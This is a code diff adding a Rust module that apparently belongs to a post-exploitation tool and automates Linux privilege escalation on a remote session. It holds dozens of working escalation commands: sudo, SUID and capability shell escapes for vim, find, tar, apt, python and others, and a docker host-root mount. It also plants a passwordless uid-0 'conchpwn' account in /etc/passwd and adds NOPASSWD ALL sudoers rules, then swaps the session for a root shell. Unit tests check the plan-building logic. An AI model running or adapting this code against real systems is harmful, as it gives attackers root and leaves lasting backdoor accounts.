@@ -1,0 +1,827 @@
+//! Autonomous privilege escalation ("get root by itself").
+//!
+//! Instead of only listing probable privilege-escalation vectors, this module turns the
+//! enumeration report into an ordered list of concrete exploit commands, executes them one
+//! by one on the session, verifies root from the command output (`id` / `id -u`), and then
+//! runs the matching *rootify* command so the interactive session itself becomes a root shell.
+//!
+//! The recipes are non-interactive variants of the embedded GTFOBins knowledge base plus
+//! capability, writable-file and group techniques. Every attempt is recorded (command,
+//! status, duration, proof) so the caller can show exactly what was tried.
+
+use std::time::{Duration, Instant};
+
+use serde::{Deserialize, Serialize};
+
+use crate::client::ControlClient;
+use crate::privesc::{self, EnumReport};
+use crate::util::now_unix;
+
+/// Default per-attempt timeout for the verification command (ms).
+pub const DEFAULT_VERIFY_TIMEOUT_MS: u64 = 8_000;
+/// Default timeout used to fire a root-shell command (ms); it is expected to time out.
+pub const DEFAULT_ROOTIFY_TIMEOUT_MS: u64 = 1_500;
+/// Default maximum number of exploit commands executed.
+pub const DEFAULT_MAX_ATTEMPTS: usize = 40;
+
+/// One executed exploit attempt.
+#[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
+pub struct Attempt {
+    /// 1-based order in which the attempt was executed.
+    pub rank: u32,
+    /// Vector id (`sudo`, `suid`, `capabilities`, `writable`, `groups`).
+    pub vector: String,
+    /// Short human description (e.g. `sudo vim (NOPASSWD)`).
+    pub title: String,
+    /// Exact command executed on the target.
+    pub command: String,
+    /// `root`, `failed` or `timeout`.
+    pub status: String,
+    pub duration_ms: u64,
+    /// Root proof extracted from the output (e.g. `uid=0(root) gid=0(root) ...`), if any.
+    pub proof: String,
+}
+
+/// Result of an autonomous escalation run.
+#[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
+pub struct Escalation {
+    pub session: String,
+    pub generated_at: u64,
+    /// True when root was proven (the verification command ran with euid 0).
+    pub root: bool,
+    /// True when the interactive session itself is now a root shell (`id -u` == 0).
+    pub session_root: bool,
+    /// User name before escalation (from enumeration).
+    pub user_before: String,
+    /// Winning attempt, when root was obtained.
+    pub method: Option<Attempt>,
+    /// Every attempt in execution order.
+    pub attempts: Vec<Attempt>,
+    pub notes: Vec<String>,
+}
+
+/// Tuning knobs for [`escalate`].
+#[derive(Debug, Clone)]
+pub struct EscalateOptions {
+    pub verify_timeout_ms: u64,
+    pub rootify_timeout_ms: u64,
+    pub max_attempts: usize,
+}
+
+impl Default for EscalateOptions {
+    fn default() -> Self {
+        Self {
+            verify_timeout_ms: DEFAULT_VERIFY_TIMEOUT_MS,
+            rootify_timeout_ms: DEFAULT_ROOTIFY_TIMEOUT_MS,
+            max_attempts: DEFAULT_MAX_ATTEMPTS,
+        }
+    }
+}
+
+/// One planned exploit: a verification command that prints root proof and exits, plus an
+/// optional rootify command that leaves the session sitting in a root shell.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct Exploit {
+    pub vector: String,
+    pub title: String,
+    pub verify: String,
+    pub rootify: Option<String>,
+}
+
+/// Does this output prove euid 0?
+///
+/// Accepts a bare `0` line (`id -u`, python `os.geteuid()`), `uid=0(...)`, `euid=0(...)` and
+/// the busybox `uid=0 gid=0 ...` form.
+pub fn is_root_output(out: &str) -> bool {
+    out.lines().any(|l| {
+        let t = l.trim();
+        t == "0"
+            || t.starts_with("uid=0(")
+            || t.starts_with("uid=0 ")
+            || t.contains("euid=0(")
+            || t.contains("euid=0 ")
+    })
+}
+
+/// Pull the root-proof line out of an output (or an empty string).
+pub fn extract_proof(out: &str) -> String {
+    for l in out.lines() {
+        let t = l.trim();
+        if t.starts_with("uid=0(") || t.contains("euid=0(") || t.starts_with("uid=0 ") {
+            return t.to_string();
+        }
+    }
+    if out.lines().any(|l| l.trim() == "0") {
+        return "euid=0".to_string();
+    }
+    String::new()
+}
+
+fn norm_bin(bin: &str) -> String {
+    let low = bin.to_ascii_lowercase();
+    let base = low.split('.').next().unwrap_or(&low).to_string();
+    for p in [
+        "python3", "python2", "python", "perl", "ruby", "php", "node", "lua", "busybox",
+    ] {
+        if base.starts_with(p) {
+            return p.to_string();
+        }
+    }
+    base
+}
+
+/// Non-interactive sudo recipes: `(verify, rootify)` for `sudo -n <path> ...`.
+fn sudo_recipe(bin: &str, path: &str) -> Option<(String, Option<String>)> {
+    let b = norm_bin(bin);
+    let p = format!("sudo -n {path}");
+    let pair = |v: String, r: String| Some((v, Some(r)));
+    match b.as_str() {
+        "bash" | "sh" | "dash" | "zsh" | "ksh" | "ash" => {
+            pair(format!("{p} -c id"), p.clone())
+        }
+        "busybox" => pair(format!("{p} sh -c id"), format!("{p} sh")),
+        "env" => pair(format!("{p} id"), format!("{p} /bin/sh")),
+        "python" | "python2" | "python3" => pair(
+            format!("{p} -c 'import os;os.system(\"id\")'"),
+            format!("{p} -c 'import os;os.execl(\"/bin/sh\",\"sh\")'"),
+        ),
+        "perl" => pair(
+            format!("{p} -e 'system(\"id\")'"),
+            format!("{p} -e 'exec \"/bin/sh\";'"),
+        ),
+        "ruby" => pair(
+            format!("{p} -e 'system(\"id\")'"),
+            format!("{p} -e 'exec \"/bin/sh\"'"),
+        ),
+        "php" => pair(
+            format!("{p} -r 'system(\"id\");'"),
+            format!("{p} -r 'system(\"/bin/sh\");'"),
+        ),
+        "node" => pair(
+            format!("{p} -e 'console.log(require(\"child_process\").execSync(\"id\").toString())'"),
+            format!("{p} -e 'require(\"child_process\").execSync(\"/bin/sh\",{{stdio:\"inherit\"}})'"),
+        ),
+        "lua" => pair(
+            format!("{p} -e 'os.execute(\"id\")'"),
+            format!("{p} -e 'os.execute(\"/bin/sh\")'"),
+        ),
+        "awk" | "gawk" | "mawk" | "nawk" => pair(
+            format!("{p} 'BEGIN{{system(\"id\")}}'"),
+            format!("{p} 'BEGIN{{system(\"/bin/sh\")}}'"),
+        ),
+        "find" => pair(
+            format!("{p} . -maxdepth 0 -exec id \\;"),
+            format!("{p} . -exec /bin/sh \\; -quit"),
+        ),
+        "vim" | "vi" | "view" | "nvim" => pair(
+            format!("{p} -es -c ':!id' -c ':q!'"),
+            format!("{p} -es -c ':!/bin/sh'"),
+        ),
+        "tar" => pair(
+            format!("{p} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=id"),
+            format!("{p} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh"),
+        ),
+        "zip" => pair(
+            format!("{p} /tmp/.conch-z.zip /etc/hosts -T -TT 'sh -c id'"),
+            format!("{p} /tmp/.conch-z.zip /etc/hosts -T -TT 'sh -c /bin/sh'"),
+        ),
+        "sed" => pair(
+            format!("{p} -n '1e id' /etc/hosts"),
+            format!("{p} -n '1e /bin/sh' /etc/hosts"),
+        ),
+        "apt" | "apt-get" => pair(
+            format!("{p} update -o APT::Update::Pre-Invoke::=id -o Dir::Etc::sourcelist=/dev/null -o Dir::Etc::sourceparts=- -o APT::Get::List-Cleanup=0"),
+            format!("{p} update -o APT::Update::Pre-Invoke::=/bin/sh -o Dir::Etc::sourcelist=/dev/null -o Dir::Etc::sourceparts=- -o APT::Get::List-Cleanup=0"),
+        ),
+        "cp" => pair(
+            format!("{p} /etc/passwd /tmp/.conch-pw && echo 'conchpwn::0:0:root:/root:/bin/sh' >> /tmp/.conch-pw && {p} /tmp/.conch-pw /etc/passwd && su -s /bin/sh conchpwn -c id"),
+            "su -s /bin/sh conchpwn".to_string(),
+        ),
+        "tee" => pair(
+            format!("echo 'conchpwn::0:0:root:/root:/bin/sh' | {p} -a /etc/passwd >/dev/null && su -s /bin/sh conchpwn -c id"),
+            "su -s /bin/sh conchpwn".to_string(),
+        ),
+        "docker" => pair(
+            format!("{p} run --rm -v /:/mnt alpine chroot /mnt id"),
+            format!("{p} run --rm -v /:/mnt -i alpine chroot /mnt /bin/sh"),
+        ),
+        "ssh" => Some((
+            format!("{p} -o ProxyCommand='id' -o ConnectTimeout=2 x 2>&1"),
+            None,
+        )),
+        _ => None,
+    }
+}
+
+/// Non-interactive SUID recipes: `(verify, rootify)` for `<suid-path> ...`.
+fn suid_recipe(bin: &str, path: &str) -> Option<(String, Option<String>)> {
+    let b = norm_bin(bin);
+    let pair = |v: String, r: String| Some((v, Some(r)));
+    match b.as_str() {
+        "bash" | "ksh" | "sh" | "dash" | "ash" => pair(format!("{path} -p -c id"), format!("{path} -p")),
+        "find" => pair(
+            format!("{path} . -maxdepth 0 -exec id \\;"),
+            format!("{path} . -exec /bin/sh -p \\; -quit"),
+        ),
+        "python" | "python2" | "python3" => pair(
+            format!("{path} -c 'import os;print(os.geteuid())'"),
+            format!("{path} -c 'import os;os.execl(\"/bin/sh\",\"sh\",\"-p\")'"),
+        ),
+        "perl" => pair(
+            format!("{path} -e 'print $>,\"\\n\"'"),
+            format!("{path} -e 'exec \"/bin/sh\",\"-p\";'"),
+        ),
+        "env" => pair(format!("{path} id"), format!("{path} /bin/sh -p")),
+        "vim" | "vi" | "view" | "nvim" => pair(
+            format!("{path} -es -c ':!id' -c ':q!'"),
+            format!("{path} -es -c ':!/bin/sh'"),
+        ),
+        "awk" | "gawk" | "mawk" | "nawk" => pair(
+            format!("{path} 'BEGIN{{system(\"id\")}}'"),
+            format!("{path} 'BEGIN{{system(\"/bin/sh\")}}'"),
+        ),
+        "tar" => pair(
+            format!("{path} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=id"),
+            format!("{path} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh"),
+        ),
+        "zip" => pair(
+            format!("{path} /tmp/.conch-z.zip /etc/hosts -T -TT 'sh -c id'"),
+            format!("{path} /tmp/.conch-z.zip /etc/hosts -T -TT 'sh -c /bin/sh'"),
+        ),
+        "ruby" => pair(
+            format!("{path} -e 'puts Process.euid; system(\"id\")'"),
+            format!("{path} -e 'exec \"/bin/sh\"'"),
+        ),
+        "php" => pair(
+            format!("{path} -r 'system(\"id\");'"),
+            format!("{path} -r 'system(\"/bin/sh\");'"),
+        ),
+        "node" => pair(
+            format!("{path} -e 'console.log(require(\"child_process\").execSync(\"id\").toString())'"),
+            format!("{path} -e 'require(\"child_process\").execSync(\"/bin/sh\",{{stdio:\"inherit\"}})'"),
+        ),
+        "lua" => pair(
+            format!("{path} -e 'os.execute(\"id\")'"),
+            format!("{path} -e 'os.execute(\"/bin/sh\")'"),
+        ),
+        "busybox" => pair(format!("{path} sh -c id"), format!("{path} sh")),
+        "sed" => pair(
+            format!("{path} -n '1e id' /etc/hosts"),
+            format!("{path} -n '1e /bin/sh' /etc/hosts"),
+        ),
+        _ => None,
+    }
+}
+
+/// cap_setuid+ep recipes for interpreters: `(verify, rootify)`.
+fn cap_recipe(bin: &str, path: &str) -> Option<(String, Option<String>)> {
+    let b = norm_bin(bin);
+    let pair = |v: String, r: String| Some((v, Some(r)));
+    match b.as_str() {
+        "python" | "python2" | "python3" => pair(
+            format!("{path} -c 'import os;os.setuid(0);os.system(\"id\")'"),
+            format!("{path} -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'"),
+        ),
+        "perl" => pair(
+            format!("{path} -e 'use POSIX qw(setuid); POSIX::setuid(0); system(\"id\");'"),
+            format!("{path} -e 'use POSIX qw(setuid); POSIX::setuid(0); exec \"/bin/sh\";'"),
+        ),
+        "ruby" => pair(
+            format!("{path} -e 'Process::Sys.setuid(0); system(\"id\")'"),
+            format!("{path} -e 'Process::Sys.setuid(0); exec \"/bin/sh\"'"),
+        ),
+        "php" => pair(
+            format!("{path} -r 'posix_setuid(0); system(\"id\");'"),
+            format!("{path} -r 'posix_setuid(0); system(\"/bin/sh\");'"),
+        ),
+        "node" => pair(
+            format!("{path} -e 'process.setuid(0); console.log(require(\"child_process\").execSync(\"id\").toString())'"),
+            format!("{path} -e 'process.setuid(0); require(\"child_process\").execSync(\"/bin/sh\",{{stdio:\"inherit\"}})'"),
+        ),
+        _ => None,
+    }
+}
+
+fn push_unique(plan: &mut Vec<Exploit>, ex: Exploit) {
+    if !plan.iter().any(|e| e.verify == ex.verify) {
+        plan.push(ex);
+    }
+}
+
+/// Turn an enumeration report into an ordered, de-duplicated exploit plan.
+///
+/// Order: generic sudo -> sudo rules -> SUID binaries -> file capabilities -> writable
+/// `/etc/passwd` -> writable sudoers -> docker group.
+pub fn build_plan(report: &EnumReport) -> Vec<Exploit> {
+    let s = &report.summary;
+    let mut plan: Vec<Exploit> = Vec::new();
+
+    // ---- sudo
+    if !s.sudo_rules.is_empty() {
+        // A NOPASSWD ALL rule (or an explicit /usr/bin/id rule) is caught by this first probe.
+        push_unique(
+            &mut plan,
+            Exploit {
+                vector: "sudo".into(),
+                title: "sudo id (generic)".into(),
+                verify: "sudo -n id".into(),
+                rootify: Some("sudo -n /bin/sh".into()),
+            },
+        );
+        push_unique(
+            &mut plan,
+            Exploit {
+                vector: "sudo".into(),
+                title: "sudo /bin/sh -c id (generic)".into(),
+                verify: "sudo -n /bin/sh -c id".into(),
+                rootify: Some("sudo -n /bin/sh".into()),
+            },
+        );
+        push_unique(
+            &mut plan,
+            Exploit {
+                vector: "sudo".into(),
+                title: "sudo /bin/bash -c id (generic)".into(),
+                verify: "sudo -n /bin/bash -c id".into(),
+                rootify: Some("sudo -n /bin/bash".into()),
+            },
+        );
+        for rule in privesc::expand_sudo_rules(&s.sudo_rules) {
+            if !rule.nopasswd {
+                continue; // `sudo -n` cannot answer a password prompt
+            }
+            let cmd = rule.command.trim();
+            if cmd.eq_ignore_ascii_case("ALL") {
+                continue; // covered by the generic probes above
+            }
+            let path = cmd.split_whitespace().next().unwrap_or("");
+            if path.is_empty() {
+                continue;
+            }
+            let bin = path.rsplit('/').next().unwrap_or(path);
+            if let Some((verify, rootify)) = sudo_recipe(bin, path) {
+                push_unique(
+                    &mut plan,
+                    Exploit {
+                        vector: "sudo".into(),
+                        title: format!("sudo {bin} (NOPASSWD)"),
+                        verify,
+                        rootify,
+                    },
+                );
+            }
+        }
+    }
+
+    // ---- SUID
+    for path in &s.suid_bins {
+        let bin = path.rsplit('/').next().unwrap_or(path);
+        if bin == "pkexec" {
+            continue;
+        }
+        if let Some((verify, rootify)) = suid_recipe(bin, path) {
+            push_unique(
+                &mut plan,
+                Exploit {
+                    vector: "suid".into(),
+                    title: format!("SUID {bin}"),
+                    verify,
+                    rootify,
+                },
+            );
+        }
+    }
+
+    // ---- file capabilities
+    for line in &s.cap_bins {
+        let Some((path, caps_raw)) = line.split_once(" cap_") else {
+            continue;
+        };
+        let path = path.trim();
+        let caps_raw = format!("cap_{caps_raw}");
+        let (caps_part, flags) = match caps_raw.split_once('=') {
+            Some((c, f)) => (c.to_string(), f.trim().to_string()),
+            None => (caps_raw.clone(), String::new()),
+        };
+        let has_setuid = caps_part.split(',').any(|c| c.trim() == "cap_setuid");
+        if has_setuid && flags.contains('e') {
+            let bin = path.rsplit('/').next().unwrap_or(path);
+            if let Some((verify, rootify)) = cap_recipe(bin, path) {
+                push_unique(
+                    &mut plan,
+                    Exploit {
+                        vector: "capabilities".into(),
+                        title: format!("cap_setuid on {bin}"),
+                        verify,
+                        rootify,
+                    },
+                );
+            }
+        }
+    }
+
+    // ---- writable /etc/passwd
+    if s.writable_files.iter().any(|f| f == "/etc/passwd") {
+        push_unique(
+            &mut plan,
+            Exploit {
+                vector: "writable".into(),
+                title: "/etc/passwd is writable — add uid-0 user".into(),
+                verify: "(grep -q '^conchpwn:' /etc/passwd 2>/dev/null || echo 'conchpwn::0:0:root:/root:/bin/sh' >> /etc/passwd) 2>/dev/null; su -s /bin/sh conchpwn -c id 2>/dev/null || su conchpwn -c id".into(),
+                rootify: Some("su -s /bin/sh conchpwn 2>/dev/null || su conchpwn".into()),
+            },
+        );
+    }
+
+    // ---- writable sudoers
+    if s.writable_files.iter().any(|f| f == "/etc/sudoers") {
+        push_unique(
+            &mut plan,
+            Exploit {
+                vector: "writable".into(),
+                title: "/etc/sudoers is writable — grant NOPASSWD".into(),
+                verify: "echo \"$(id -un) ALL=(ALL) NOPASSWD: ALL\" >> /etc/sudoers 2>/dev/null; sudo -n id".into(),
+                rootify: Some("sudo -n /bin/sh".into()),
+            },
+        );
+    }
+    if s.writable_files.iter().any(|f| f == "/etc/sudoers.d/") {
+        push_unique(
+            &mut plan,
+            Exploit {
+                vector: "writable".into(),
+                title: "/etc/sudoers.d is writable — drop a NOPASSWD rule".into(),
+                verify: "echo \"$(id -un) ALL=(ALL) NOPASSWD: ALL\" > /etc/sudoers.d/99-conch 2>/dev/null; chmod 440 /etc/sudoers.d/99-conch 2>/dev/null; sudo -n id".into(),
+                rootify: Some("sudo -n /bin/sh".into()),
+            },
+        );
+    }
+
+    // ---- docker group
+    if s.docker_group {
+        push_unique(
+            &mut plan,
+            Exploit {
+                vector: "groups".into(),
+                title: "docker group — mount the host root".into(),
+                verify: "docker run --rm -v /:/mnt alpine chroot /mnt id 2>/dev/null".into(),
+                rootify: Some("docker run --rm -v /:/mnt -i alpine chroot /mnt /bin/sh".into()),
+            },
+        );
+    }
+
+    plan
+}
+
+async fn uid_is_zero(client: &ControlClient, session: &str) -> bool {
+    match client.run(session, "id -u", Some(4_000)).await {
+        Ok(r) => !r.timed_out && r.output.lines().any(|l| l.trim() == "0"),
+        Err(_) => false,
+    }
+}
+
+/// Autonomous escalation using an existing enumeration report.
+pub async fn escalate_with_report(
+    client: &ControlClient,
+    session: &str,
+    report: &EnumReport,
+    opts: &EscalateOptions,
+) -> Result<Escalation, String> {
+    let user_before = report.summary.user.clone();
+    let plan = build_plan(report);
+    let mut attempts: Vec<Attempt> = Vec::new();
+    let mut notes: Vec<String> = Vec::new();
+    let max = opts.max_attempts.max(1);
+
+    for (idx, ex) in plan.iter().take(max).enumerate() {
+        let started = Instant::now();
+        let run = match client
+            .run(session, &ex.verify, Some(opts.verify_timeout_ms))
+            .await
+        {
+            Ok(r) => r,
+            Err(e) => return Err(format!("escalation attempt failed to run: {e}")),
+        };
+        let out = run.output.trim().to_string();
+        let root = !run.timed_out && is_root_output(&out);
+        let status = if root {
+            "root"
+        } else if run.timed_out {
+            "timeout"
+        } else {
+            "failed"
+        };
+        let attempt = Attempt {
+            rank: (idx + 1) as u32,
+            vector: ex.vector.clone(),
+            title: ex.title.clone(),
+            command: ex.verify.clone(),
+            status: status.to_string(),
+            duration_ms: started.elapsed().as_millis() as u64,
+            proof: if root {
+                extract_proof(&out)
+            } else {
+                String::new()
+            },
+        };
+        attempts.push(attempt.clone());
+
+        if root {
+            let mut session_root = false;
+            if let Some(rootify) = &ex.rootify {
+                // The root-shell command normally does not return (it leaves a shell reading
+                // the session), so a timeout here is expected and fine.
+                let _ = client
+                    .run(session, rootify, Some(opts.rootify_timeout_ms))
+                    .await;
+                for _ in 0..3 {
+                    tokio::time::sleep(Duration::from_millis(200)).await;
+                    if uid_is_zero(client, session).await {
+                        session_root = true;
+                        break;
+                    }
+                }
+            }
+            if !session_root {
+                notes.push(format!(
+                    "root was proven by the command, but the session itself is still uid {} — run the exploit command manually (e.g. `{}`) to keep an interactive root shell",
+                    if report.summary.uid.is_empty() { "?" } else { &report.summary.uid },
+                    ex.rootify.clone().unwrap_or_else(|| ex.verify.clone())
+                ));
+            }
+            return Ok(Escalation {
+                session: session.to_string(),
+                generated_at: now_unix(),
+                root: true,
+                session_root,
+                user_before,
+                method: Some(attempt),
+                attempts,
+                notes,
+            });
+        }
+    }
+
+    if plan.len() > max {
+        notes.push(format!(
+            "stopped after {max} of {} candidate(s) — raise --max-attempts to try the rest",
+            plan.len()
+        ));
+    }
+    if plan.is_empty() {
+        notes.push(
+            "enumeration found no auto-exploitable vector (NOPASSWD sudo, exploitable SUID, cap_setuid interpreter, writable /etc/passwd or sudoers, docker group)".into(),
+        );
+    }
+    Ok(Escalation {
+        session: session.to_string(),
+        generated_at: now_unix(),
+        root: false,
+        session_root: false,
+        user_before,
+        method: None,
+        attempts,
+        notes,
+    })
+}
+
+/// Autonomous escalation: check whether the session is already root, enumerate, execute the
+/// exploit plan and try to leave the session as a root shell.
+pub async fn escalate(
+    client: &ControlClient,
+    session: &str,
+    opts: &EscalateOptions,
+) -> Result<Escalation, String> {
+    // Already root? (`id` prints uid=0(root) ...).
+    if let Ok(run) = client.run(session, "id", Some(4_000)).await {
+        if !run.timed_out && run.output.lines().any(|l| l.trim().starts_with("uid=0(")) {
+            return Ok(Escalation {
+                session: session.to_string(),
+                generated_at: now_unix(),
+                root: true,
+                session_root: true,
+                user_before: "root".into(),
+                method: None,
+                attempts: Vec::new(),
+                notes: vec!["session is already uid 0 (root)".into()],
+            });
+        }
+    }
+    let report = privesc::enumerate(client, session, None).await?;
+    escalate_with_report(client, session, &report, opts).await
+}
+
+/// Human-readable rendering of an escalation run for the CLI / MCP text content.
+pub fn render_escalation_human(e: &Escalation) -> String {
+    let mut out = String::new();
+    if e.root {
+        match &e.method {
+            Some(m) => {
+                out.push_str(&format!(
+                    "ROOT on {} — {} [{}] in {} ms\n  command : {}\n  proof   : {}\n  session : {}\n",
+                    e.session,
+                    m.title,
+                    m.vector,
+                    m.duration_ms,
+                    m.command,
+                    if m.proof.is_empty() { "euid 0" } else { &m.proof },
+                    if e.session_root {
+                        "interactive shell is now root (id -u = 0)"
+                    } else {
+                        "root verified for the command; interactive shell not replaced"
+                    }
+                ));
+            }
+            None => out.push_str(&format!(
+                "ROOT on {} — the session is already root (uid 0).\n",
+                e.session
+            )),
+        }
+    } else {
+        out.push_str(&format!(
+            "NOT ROOT on {} — {} candidate(s) executed, none produced euid 0.\n",
+            e.session,
+            e.attempts.len()
+        ));
+    }
+    if !e.attempts.is_empty() {
+        out.push_str("\nAttempts:\n");
+        for a in &e.attempts {
+            out.push_str(&format!(
+                "  #{:<2} {:<8} {:<7} {:>5} ms  {:<12} {}\n",
+                a.rank, a.status, a.vector, a.duration_ms, a.title, a.command
+            ));
+        }
+    }
+    if !e.notes.is_empty() {
+        out.push_str("\nNotes:\n");
+        for n in &e.notes {
+            out.push_str(&format!("  - {n}\n"));
+        }
+    }
+    out
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::privesc::{EnumReport, Summary};
+
+    fn report_with(summary: Summary) -> EnumReport {
+        EnumReport {
+            session: "s1".into(),
+            os: "unix".into(),
+            generated_at: 0,
+            checks: Vec::new(),
+            summary,
+        }
+    }
+
+    #[test]
+    fn root_proof_parser_accepts_uid_euid_and_bare_zero() {
+        assert!(is_root_output("uid=0(root) gid=0(root) groups=0(root)"));
+        assert!(is_root_output(
+            "uid=1000(bob) gid=1000(bob) euid=0(root) groups=1000(bob)"
+        ));
+        assert!(is_root_output("0\n"));
+        assert!(is_root_output("noise\n0\nmore"));
+        assert!(is_root_output("uid=0 gid=0 groups=0"));
+        assert!(!is_root_output(
+            "uid=1000(bob) gid=1000(bob) groups=1000(bob)"
+        ));
+        assert!(!is_root_output(
+            "uid=1000(bob) gid=1000(bob) euid=1000(bob)"
+        ));
+        assert!(!is_root_output("sudo: a password is required"));
+        assert!(!is_root_output(""));
+    }
+
+    #[test]
+    fn proof_extraction_prefers_the_id_line() {
+        assert_eq!(
+            extract_proof("warning\nuid=0(root) gid=0(root) groups=0(root)\n"),
+            "uid=0(root) gid=0(root) groups=0(root)"
+        );
+        assert_eq!(extract_proof("0\n"), "euid=0");
+        assert_eq!(extract_proof("nothing"), "");
+    }
+
+    #[test]
+    fn plan_covers_sudo_suid_caps_writable_in_order() {
+        let s = Summary {
+            user: "bob".into(),
+            uid: "1000".into(),
+            sudo_rules: vec!["(ALL) NOPASSWD: /usr/bin/vim".into()],
+            suid_bins: vec!["/usr/bin/find".into(), "/usr/bin/pkexec".into()],
+            cap_bins: vec!["/usr/bin/python3 cap_setuid=ep".into()],
+            writable_files: vec!["/etc/passwd".into()],
+            ..Default::default()
+        };
+        let plan = build_plan(&report_with(s));
+        let vectors: Vec<&str> = plan.iter().map(|e| e.vector.as_str()).collect();
+        assert_eq!(
+            vectors,
+            vec![
+                "sudo",
+                "sudo",
+                "sudo",
+                "sudo",
+                "suid",
+                "capabilities",
+                "writable"
+            ]
+        );
+        assert!(plan[0].verify.contains("sudo -n id"));
+        let vim = plan.iter().find(|e| e.title.contains("vim")).unwrap();
+        assert!(vim.verify.contains("-es -c ':!id'"));
+        assert!(vim.rootify.as_deref().unwrap().contains(":!/bin/sh"));
+        let find = plan.iter().find(|e| e.title == "SUID find").unwrap();
+        assert!(find.verify.contains("-exec id"));
+        assert!(find.rootify.as_deref().unwrap().contains("/bin/sh -p"));
+        let py = plan.iter().find(|e| e.title.contains("python3")).unwrap();
+        assert!(py.verify.contains("os.setuid(0)"));
+        let pw = plan
+            .iter()
+            .find(|e| e.title.contains("/etc/passwd"))
+            .unwrap();
+        assert!(pw.verify.contains("conchpwn::0:0"));
+        assert_eq!(
+            pw.rootify.as_deref(),
+            Some("su -s /bin/sh conchpwn 2>/dev/null || su conchpwn")
+        );
+    }
+
+    #[test]
+    fn plan_skips_password_sudo_rules_and_dedupes() {
+        let s = Summary {
+            sudo_rules: vec![
+                "(ALL) /usr/bin/vim".into(),
+                "(ALL) NOPASSWD: /usr/bin/vim".into(),
+                "(ALL) NOPASSWD: /usr/bin/vim".into(),
+            ],
+            suid_bins: vec!["/usr/bin/find".into(), "/bin/find".into()],
+            ..Default::default()
+        };
+        let plan = build_plan(&report_with(s));
+        // 3 generic sudo probes + 1 vim recipe + 1 find recipe (the second find is the same
+        // binary with the same verify command only if the path matches; /bin/find differs).
+        let vim_count = plan
+            .iter()
+            .filter(|e| e.title == "sudo vim (NOPASSWD)")
+            .count();
+        assert_eq!(vim_count, 1);
+        assert!(!plan
+            .iter()
+            .any(|e| e.title == "sudo vim" && !e.title.contains("NOPASSWD")));
+    }
+
+    #[test]
+    fn plan_handles_all_rule_and_docker_group() {
+        let s = Summary {
+            sudo_rules: vec!["(ALL) NOPASSWD: ALL".into()],
+            docker_group: true,
+            writable_files: vec!["/etc/sudoers".into(), "/etc/sudoers.d/".into()],
+            ..Default::default()
+        };
+        let plan = build_plan(&report_with(s));
+        assert_eq!(plan.iter().filter(|e| e.vector == "sudo").count(), 3);
+        assert!(plan
+            .iter()
+            .any(|e| e.title.contains("/etc/sudoers is writable")));
+        assert!(plan
+            .iter()
+            .any(|e| e.title.contains("/etc/sudoers.d is writable")));
+        assert!(plan.iter().any(|e| e.vector == "groups"));
+    }
+
+    #[test]
+    fn empty_report_builds_empty_plan() {
+        assert!(build_plan(&report_with(Summary::default())).is_empty());
+    }
+
+    #[test]
+    fn human_render_mentions_root_and_attempts() {
+        let e = Escalation {
+            session: "s1".into(),
+            generated_at: 0,
+            root: true,
+            session_root: true,
+            user_before: "bob".into(),
+            method: Some(Attempt {
+                rank: 2,
+                vector: "sudo".into(),
+                title: "sudo vim (NOPASSWD)".into(),
+                command: "sudo -n /usr/bin/vim -es -c ':!id' -c ':q!'".into(),
+                status: "root".into(),
+                duration_ms: 12,
+                proof: "uid=0(root) gid=0(root) groups=0(root)".into(),
+            }),
+            attempts: vec![],
+            notes: vec![],
+        };
+        let text = render_escalation_human(&e);
+        assert!(text.starts_with("ROOT on s1"));
+        assert!(text.contains("sudo vim (NOPASSWD)"));
+        assert!(text.contains("uid=0(root)"));
+    }
+}
